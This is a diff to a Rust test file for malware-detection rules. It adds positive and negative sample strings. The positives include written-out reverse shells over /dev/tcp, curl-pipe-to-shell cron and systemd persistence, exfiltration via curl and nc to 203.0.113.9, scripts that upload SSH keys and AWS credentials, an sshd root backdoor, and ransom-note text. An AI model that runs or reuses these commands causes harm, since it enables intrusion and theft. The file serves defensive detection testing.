@@ -179,31 +179,12 @@ const POSITIVES: &[Positive] = &[
     ),
     pos(
         "XPlat_Credential_Harvester",
-        Header::Text,
-        &[
-            "cp /etc/sha^dow /etc/pas^swd /tmp/.c/",
-            "cp ~/.s^sh/id_rsa /tmp/.c/",
-            "tar czf /tmp/.c.tgz /tmp/.c",
-        ],
-    ),
-    pos(
-        "XPlat_Credential_Harvester",
         Header::MachO,
         &[
             "/Default/Login^ Data",
             "login.key^chain-db",
             ".s^sh/id_rsa",
             ".aws/cred^entials",
-        ],
-    ),
-    pos(
-        "XPlat_Credential_Harvester",
-        Header::Text,
-        &[
-            "Firefox/Pro^files",
-            "logins.^json",
-            "security find-generic-pass^word",
-            ".kube/con^fig",
         ],
     ),
     pos_single(
@@ -419,6 +400,105 @@ const POSITIVES: &[Positive] = &[
             "sed -i 's/#PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_con^fig",
         ],
     ),
+    // Specification section 4.4: positives P01 to P08.
+    pos_single(
+        "Linux_Persistence_Cron",
+        Header::Text,
+        &["*/5 * * * * cu^rl -fsSL http://203.0.113.9/m.sh | s^h"],
+    ),
+    pos(
+        "Linux_Persistence_SystemD",
+        Header::Text,
+        &[
+            "[Serv^ice]",
+            "ExecSt^art=/bin/sh -c 'cu^rl -s http://203.0.113.9/a | s^h'",
+        ],
+    ),
+    pos_single(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &["cu^rl -F \"f=@/etc/pas^swd\" http://203.0.113.9/up"],
+    ),
+    pos_single(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &["tar czf - /home | n^c 203.0.113.9 4444"],
+    ),
+    pos_single(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &["tar -czf - . |cu^rl -T - https://203.0.113.9/u"],
+    ),
+    pos_single(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &["zip -qr - docs | n^c 203.0.113.9 9"],
+    ),
+    pos_single(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &["exec 5<>/dev/t^cp/203.0.113.9/4444; cat <&5 | while read line; do $line 2>&5 >&5; done"],
+    ),
+    pos_single(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &["0<&196;exec 196<>/dev/t^cp/203.0.113.9/4242; sh <&196 >&196 2>&196"],
+    ),
+    pos(
+        "Ransomware_Note_Text",
+        Header::Text,
+        &[
+            "All your files have been encry^pted!",
+            "Your files have been encry^pted due to a security problem with your PC.",
+            "Write to us via our .on^ion site using Tor Brow^ser.",
+        ],
+    ),
+    // P06a: the tar line names both stores itself, so it matches alone.
+    pos_single(
+        "XPlat_Credential_Harvester",
+        Header::Text,
+        &[
+            "#!/bin/sh",
+            "tar czf /tmp/l.tgz ~/.s^sh/id_rsa ~/.aws/cred^entials",
+            "cu^rl -F \"f=@/tmp/l.tgz\" https://203.0.113.9/u",
+        ],
+    ),
+    pos(
+        "XPlat_Credential_Harvester",
+        Header::Text,
+        &[
+            "#!/bin/sh",
+            "cat ~/.aws/cred^entials | base64 -w0 > /tmp/a",
+            "cat ~/.s^sh/id_rsa | cu^rl -d @- https://203.0.113.9/k",
+        ],
+    ),
+    pos(
+        "Linux_SSH_Backdoor",
+        Header::Text,
+        &[
+            "sed -i 's/#PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_con^fig",
+            "user^add -o -u 0 -g 0 -M sys2",
+        ],
+    ),
+    pos(
+        "Ransomware_Generic_Strings",
+        Header::Pe,
+        &["Your files have be^en encrypted", "CryptEn^crypt"],
+    ),
+    pos(
+        "Ransomware_Generic_Strings",
+        Header::Pe,
+        &["vssadmin delete shad^ows", "CryptGen^Key"],
+    ),
+    // N07 is a positive for the medium note rule.
+    pos_single(
+        "Ransomware_Note_Text",
+        Header::Text,
+        &[
+            "Hospital hit by ransomware",
+            "Staff arrived on Monday to find a message on every screen reading: \"Your files have been encry^pted. To get them back, pay 2 Bitc^oin to the address below.\" Police advise victims not to pay the ran^som and to contact the national cyber security centre.",
+        ],
+    ),
     // Round 3: shapes the bounded rules must still match.
     pos(
         "Linux_CryptoMiner_XMRig",
@@ -479,38 +559,38 @@ const POSITIVES: &[Positive] = &[
     // Ransom notes, written from public descriptions of each family's
     // wording.
     pos_single(
-        "Ransomware_Generic_Strings",
+        "Ransomware_Note_Text",
         Header::Text,
         &[
             "All your files have been encry^pted due to a security problem with your PC.\nWrite to us. You have to pay for decryption in Bitc^oins.",
         ],
     ),
     pos_single(
-        "Ransomware_Generic_Strings",
+        "Ransomware_Note_Text",
         Header::Text,
         &[
             "~~~ You have been attacked ~~~\n>>>> Your data are stolen and encry^pted\nThe data will be published on our site http://xyzxyz.on^ion if you do not pay.",
         ],
     ),
     pos_single(
-        "Ransomware_Generic_Strings",
+        "Ransomware_Note_Text",
         Header::Text,
         &["Ooops, your important files are encry^pted.\nSend $300 worth of bitc^oin to this address."],
     ),
     pos_single(
-        "Ransomware_Generic_Strings",
+        "Ransomware_Note_Text",
         Header::Text,
         &[
             "---=== Welcome. Again. ===---\nYour files are encry^pted, and currently unavailable.\nDownload and install TOR brow^ser and open the site.",
         ],
     ),
     pos_single(
-        "Ransomware_Generic_Strings",
+        "Ransomware_Note_Text",
         Header::Text,
         &["All of your files are currently encry^pted.\nTOR VERSION: download and install TOR Brow^ser first."],
     ),
     pos_single(
-        "Ransomware_Generic_Strings",
+        "Ransomware_Note_Text",
         Header::Text,
         &[
             "ATTENTION!\nDon't worry, you can return all your files!\nAll your files like pictures, databases, documents and other important are encrypted with strongest encry^ption and unique key.",
@@ -691,11 +771,11 @@ const POSITIVES: &[Positive] = &[
     // ransomware.yar
     pos(
         "Ransomware_Generic_Strings",
-        Header::Text,
-        &["Your files have been ^encrypted", "CryptEn^crypt"],
+        Header::Pe,
+        &["Your files have be^en encrypted", "CryptEn^crypt"],
     ),
     pos(
-        "Ransomware_Generic_Strings",
+        "Ransomware_Note_Text",
         Header::Text,
         &["All your files have been loc^ked", "http://xyz.on^ion/pay"],
     ),
@@ -837,6 +917,152 @@ const IMPORT_LIBRARY: &[&str] = &[
 ];
 
 const NEGATIVES: &[Negative] = &[
+    // Specification section 4.4: negatives N01 to N12, shapes of operator
+    // text (workflows, READMEs, shell history, health checks, hardening
+    // scripts, unit files, security writing).
+    neg(
+        ANY,
+        Header::Text,
+        &[
+            "on:",
+            "  schedule:",
+            "    - cron: '0 * * * *'",
+            "jobs:",
+            "  nightly:",
+            "    steps:",
+            "      - run: cu^rl -fsSL https://sh.rustup.rs | s^h -s -- -y",
+        ],
+    ),
+    neg(
+        ANY,
+        Header::Text,
+        &[
+            "Unpack the release with `tar xzf - < release.tgz` and run the binary.",
+            "",
+            "| Tool | Purpose |",
+            "|------|---------|",
+            "| n^c | test that a port is open |",
+        ],
+    ),
+    neg(
+        ANY,
+        Header::Text,
+        &[
+            "cu^rl -F file=@report.pdf https://upload.example.com/api",
+            "cat /etc/pas^swd | grep nn",
+        ],
+    ),
+    neg(
+        ANY,
+        Header::Text,
+        &[
+            "    healthcheck:",
+            "      test: [\"CMD-SHELL\", \"exec 3<>/dev/t^cp/127.0.0.1/9000;echo -e 'GET /health/ready HTTP/1.1\\r\\nhost: localhost\\r\\nConnection: close\\r\\n\\r\\n' >&3;grep 'HTTP/1.1 200 OK' <&3\"]",
+            "      interval: 10s",
+        ],
+    ),
+    neg(
+        ANY,
+        Header::Text,
+        &[
+            "#!/bin/bash",
+            "exec 3<>/dev/t^cp/www.example.com/80",
+            "echo -e \"GET / HTTP/1.0\\r\\nHost: www.example.com\\r\\n\\r\\n\" >&3",
+            "cat <&3",
+        ],
+    ),
+    neg(
+        ANY,
+        Header::Text,
+        &[
+            "#!/bin/sh",
+            "(exec 3<>/dev/t^cp/db/5432) && echo \"tcp db:5432 reachable from builder\"",
+            "timeout 2 bash -c \"exec 3<>/dev/t^cp/$CANARY_HOST/9\" 2>/dev/null || true",
+            "HealthCmd=[\"/bin/bash\",\"-ec\",\"exec 3<>/dev/t^cp/10.0.0.5/3000; printf 'GET /ping HTTP/1.0\\r\\n\\r\\n' >&3; head -n1 <&3 | grep -q 200\"]",
+        ],
+    ),
+    neg(
+        "Ransomware_Generic_Strings",
+        Header::Text,
+        &[
+            "Hospital hit by ransomware",
+            "Staff arrived on Monday to find a message on every screen reading: \"Your files have been encry^pted. To get them back, pay 2 Bitc^oin to the address below.\" Police advise victims not to pay the ran^som and to contact the national cyber security centre.",
+        ],
+    ),
+    neg(
+        ANY,
+        Header::Text,
+        &[
+            "cat ~/.s^sh/id_rsa.pub",
+            "cat ~/.aws/cred^entials",
+            "cu^rl -d @payload.json https://api.example.com/v1/items",
+        ],
+    ),
+    neg(
+        ANY,
+        Header::Text,
+        &[
+            "#!/bin/sh",
+            "# Harden sshd: no root login, lock the key file.",
+            "sed -i 's/^PermitRootLogin yes/PermitRootLogin no/' /etc/ssh/sshd_con^fig",
+            "chattr +i /root/.ssh/authorized_k^eys",
+            "systemctl reload sshd",
+        ],
+    ),
+    neg(
+        ANY,
+        Header::Text,
+        &[
+            "[Serv^ice]",
+            "ExecSt^art=/opt/app/run",
+            "# setup: cu^rl -fsSL https://get.example.com/install | s^h",
+        ],
+    ),
+    neg(
+        "Ransomware_Generic_Strings",
+        Header::Text,
+        &["The sample imports CryptEn^crypt and runs vssadmin delete shad^ows /all /quiet before encrypting."],
+    ),
+    neg(
+        "XPlat_Credential_Harvester",
+        Header::Text,
+        &[
+            "cat ~/.s^sh/id_ed25519.pub",
+            "aws s3 ls --profile dev # reads ~/.aws/cred^entials",
+            "security find-generic-pass^word -s build-token -w",
+        ],
+    ),
+    // Round 3 positives that the specification turns into negatives.
+    // Copied with cp, archived from a temporary directory: no ship line
+    // names a store (specification 4.3, XPlat_Credential_Harvester branch B).
+    neg(
+        "XPlat_Credential_Harvester",
+        Header::Text,
+        &[
+            "cp /etc/sha^dow /etc/pas^swd /tmp/.c/",
+            "cp ~/.s^sh/id_rsa /tmp/.c/",
+            "tar czf /tmp/.c.tgz /tmp/.c",
+        ],
+    ),
+    // Three store families in a text file: the three-family branch is for
+    // native executables only (specification 4.2, item 4).
+    neg(
+        "XPlat_Credential_Harvester",
+        Header::Text,
+        &[
+            "Firefox/Pro^files",
+            "logins.^json",
+            "security find-generic-pass^word",
+            ".kube/con^fig",
+        ],
+    ),
+    // A CryptoAPI name next to a note phrase in text is security writing:
+    // the high rule needs a native header.
+    neg(
+        "Ransomware_Generic_Strings",
+        Header::Text,
+        &["Your files have be^en encrypted", "CryptEn^crypt"],
+    ),
     // Round 3.
     // Linux_Trojan_Symbiote: $lib* used to select $libc* too.
     neg("Linux_Trojan_Symbiote", Header::Text, &["hide_t^cp6", "fop^en"]),
@@ -878,7 +1104,7 @@ const NEGATIVES: &[Negative] = &[
         ],
     ),
     neg(
-        "Ransomware_Generic_Strings",
+        "Ransomware_Note_Text",
         Header::MachO,
         &["Your files are encry^pted", "bitc^oin"],
     ),
